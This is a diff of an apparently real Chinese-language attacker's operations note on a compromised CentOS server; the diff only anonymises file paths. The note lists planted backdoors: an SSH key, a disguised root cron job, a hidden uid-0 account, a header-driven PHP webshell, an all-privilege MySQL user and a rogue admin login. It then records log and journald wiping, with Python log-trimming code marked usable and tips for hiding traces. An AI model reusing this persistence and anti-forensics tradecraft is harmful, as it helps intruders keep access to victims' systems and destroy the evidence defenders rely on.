@@ -6,7 +6,7 @@
 CentOS 7.9  kernel 3.10.0-1160.119.1.el7.x86_64
 rsyslog + auditd(running) + journald(persistent, /var/log/journal 存在)
 nginx + PHP 5.4.16 + Java 8 + MySQL 5.7.44
-应用 stdout → /home/server/output/admin  (1.1 GB, O_APPEND)
+应用 stdout → <WORKDIR>/output/admin  (1.1 GB, O_APPEND)
 ```
 
 前置：root 来自 `root-service-file-write-privesc`（`/cmd/saveImage` 免鉴权 root 写 + 软链 authorized_keys）。
@@ -18,7 +18,7 @@ nginx + PHP 5.4.16 + Java 8 + MySQL 5.7.44
 | SSH | `/root/.ssh/authorized_keys` = 我们的 2048-bit RSA 公钥（402 B） |
 | cron | `*/5 * * * * /usr/local/sbin/sysvcs-helper`（700，mtime 伪装 2024-06-28） |
 | 账号 | `sysvcs:x:0:0:...:/usr/lib/.cache:/bin/bash`（`su` 实测 `uid=0`） |
-| PHP 内存马 | `.user.ini` → `auto_prepend_file=/home/www/welive/includes/core.cache.php`，header `X-Sync-Id/X-Sync-Cmd` |
+| PHP 内存马 | `.user.ini` → `auto_prepend_file=<WORKDIR>/welive/includes/core.cache.php`，header `X-Sync-Id/X-Sync-Cmd` |
 | MySQL | `dbmaint@'%'` ALL PRIVILEGES WITH GRANT OPTION |
 | 后台 | `tbl_admin_account` 插 `sysvc` role=1，登录返 `{"code":200,"roleId":1}` |
 
@@ -36,14 +36,14 @@ nginx + PHP 5.4.16 + Java 8 + MySQL 5.7.44
 | `/var/log/cron` | 193 行 | 189 行 |
 | `/var/log/messages` | 405 行 | 404 行 |
 | `/var/log/audit/audit.log` | 23654 行 | 23240 行 |
-| `/home/server/output/admin` | 1,175,930,809 B | 1,175,527,698 B（删 1692 行，只重写 2.26 MB 尾部） |
+| `<WORKDIR>/output/admin` | 1,175,930,809 B | 1,175,527,698 B（删 1692 行，只重写 2.26 MB 尾部） |
 | journald `system.journal` | 83 条命中 | 0（停服 → 删 active → 启服） |
 
 ## 尾部手术代码（可用）
 
 ```python
 import re, os
-p = "/home/server/output/admin"
+p = "<WORKDIR>/output/admin"
 pat = re.compile(b"<IP>")            # 目标机 python2.7：heredoc 里不要写中文
 off = None; pos = 0
 with open(p, "rb") as f:
@@ -72,7 +72,7 @@ with open(p, "r+b") as f:
    `SyntaxError: Non-ASCII character '\xe5'`，Java 日志那步**静默失败**（脚本继续往下跑，容易误判已完成）
 2. helper 的功能段被追加到 `exit 0` 之后 → 手动跑 rc=0 但 secure/audit 一条没少
 3. `journalctl --rotate` 无报错但没轮转 → 改为 stop socket+service / rm active / start
-4. `/tmp/.af.out` 是 root 建的，webshell(apache) 删不掉（sticky 位）→ 之后状态文件改放 `/home/www/welive/upload/.st`
+4. `/tmp/.af.out` 是 root 建的，webshell(apache) 删不掉（sticky 位）→ 之后状态文件改放 `<WORKDIR>/welive/upload/.st`
 5. 状态文件留在网页目录里含 `secure= audit=` 字样本身是指纹 → 验证完改到 `/var/lib/misc/.st`（600）
 
 ## 免登录验证输出（决定性证据）
